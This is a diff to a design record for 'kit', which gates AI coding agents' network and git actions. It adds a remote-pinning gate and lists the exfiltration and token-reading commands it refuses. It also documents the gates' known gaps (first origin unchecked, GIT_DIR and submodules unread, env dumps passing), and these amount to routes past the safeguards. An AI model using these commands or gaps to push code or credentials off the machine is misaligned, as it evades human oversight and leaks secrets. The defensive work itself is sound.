@@ -2,7 +2,7 @@
 id: ADR-0012
 title: Leaving the box is a gated action — what an agent sends past the machine and the repository
 status: proposed
-enforced_by: [src/install-gate-irreversible.test.ts, src/gh-token-actions.test.ts, src/gh-token-actions-access.test.ts, src/install-gate-token-reads.test.ts, src/install-gate-exfil.test.ts, src/broker/gates.test.ts, src/broker/fetch-tool.test.ts, src/gate-egress-codex.test.ts]
+enforced_by: [src/install-gate-irreversible.test.ts, src/gh-token-actions.test.ts, src/gh-token-actions-access.test.ts, src/install-gate-token-reads.test.ts, src/install-gate-exfil.test.ts, src/install-gate-remote-pin.test.ts, src/broker/gates.test.ts, src/broker/fetch-tool.test.ts, src/gate-egress-codex.test.ts]
 ---
 
 # ADR-0012: leaving the box is a gated action
@@ -110,6 +110,23 @@ payload on stdin.
 
   The host it sends to is not checked: `curl https://…` with no env file passes `gate-bash`. The
   test is `src/install-gate-exfil.test.ts`.
+- **Class 1, partly, for every harness: `gate-bash` pins git to origin's host**
+  (`src/install-gate-remote-pin.ts`). Measured on 2026-12-18 with the built `kit gate-bash` and a
+  Claude Code payload, in a repository whose origin is `https://github.com/o/r.git`; each exited 0
+  on `main` before this line and exits 2 now:
+  - `git push https://x.example/r.git feature`, and `git push mirror feature` where the remote
+    `mirror` is on `x.example`;
+  - `git remote set-url origin https://x.example/r.git` and `git remote add x https://x.example/r.git`;
+  - `git config remote.origin.url https://x.example/r.git`,
+    `git config --global url.https://x.example/.insteadOf https://github.com/`, and the same keys
+    given to `git -c` (`git -c remote.origin.pushurl=git@x.example:r.git push origin feature`).
+
+  The remotes are read from git's config files under the command's directory, without running
+  git, with `insteadOf` rewrites applied. `git push origin feature`, a push or a remote on
+  origin's host, a local path and a host listed in the signed `[scope].egress` (the list
+  `gate-egress` reads) pass. In a repository with no origin, `git remote add origin <url>` passes,
+  since it sets the pin, and every other host is refused. The test is
+  `src/install-gate-remote-pin.test.ts`; it runs a Claude Code and a Codex payload.
 - **Class 1, partly: `gate-egress`, opt in.** `kit agent-config --broker-gate` installs it in
   Claude Code and, since #1335, in Codex (a `^Bash$` group in `.codex/config.toml`, which runs only
   once the person trusts it in Codex's `/hooks`). Under a signed `[scope].egress`, it refuses a host
@@ -166,10 +183,16 @@ Each of these passed on `main` on 2026-12-04 (`gate-bash` exit 0, or `gate-egres
 - **The forge token, the reads kit does not refuse.** A bare `env`, `printenv` or `set` prints
   every variable, the tokens included; it is too common to refuse, so it passes (`printenv >> .env`
   is refused by `src/install-gate-exfil.ts`). So do a filter pattern shorter than 4 characters
-  (`env | grep CI`), `git config --list`, a token written into a remote URL (`git remote -v`), a
-  program that reads the environment itself (`node -e "console.log(process.env.GH_TOKEN)"`,
-  `cat /proc/self/environ`), `~/.netrc`, `glab auth status --show-token`, a token name kit does not
-  list, and a token file read by a program outside the reader list.
+  (`env | grep CI`), `git config --list`, a token written into a remote URL (`git remote -v`),
+  `glab auth status --show-token`, a token name kit does not list, and a token file read by a
+  program outside the reader list. A program that names a listed token or token file in its own
+  code (`node -e "console.log(process.env.GH_TOKEN)"`), `/proc/<pid>/environ` and `~/.netrc` are
+  refused.
+- **Class 1, the remote pin's limits:** the first origin of a repository is not checked
+  (`git remote add origin <url>` in a repository with none, and `git clone <url>`, set the pin);
+  `GIT_DIR`, `GIT_CONFIG_*` and `include` directives are not read; a submodule's own remotes are
+  not read; and another repository on origin's host (another account on `github.com`) passes,
+  since the pin compares hosts, not repositories.
 - **Class 1, from a long-running local process:** a daemon, mount or server that acts for the
   agent outside a tool call. The gates read one tool call at a time, so they see only the command
   that starts it. Measured on 2026-12-06 with a Claude Code and a Codex payload: with the opt-in,
@@ -219,7 +242,8 @@ Each of these passed on `main` on 2026-12-04 (`gate-bash` exit 0, or `gate-egres
 - kit-research `agent-vm-yolo-herdr-paseo-vs-kit.md`: the measurement table "What kit refuses
   inside the box", its verdict, and its owner items 3 and 6;
 - kit: `src/install-gate-irreversible.ts`, `src/gh-token-actions.ts` (kit#1148, #1321),
-  `src/install-gate-exfil.ts` (#1322), `src/install-gate-token-reads.ts`, `src/kit-deny-rules.ts`, `src/commands/gate.ts`
+  `src/install-gate-exfil.ts` (#1322), `src/install-gate-token-reads.ts`, `src/install-gate-remote-pin.ts`,
+  `src/kit-deny-rules.ts`, `src/commands/gate.ts`
   (`cmdGateEgress`), `src/broker/extract.ts`, `src/broker/fetch-tool.ts` (#1307),
   `src/agent-config.ts` (`installBrokerGates`), `src/agent-config-codex-egress.ts` (#1335);
 - ADR-0010 (the `ask` outcome) and ADR-0001 (no model decides).
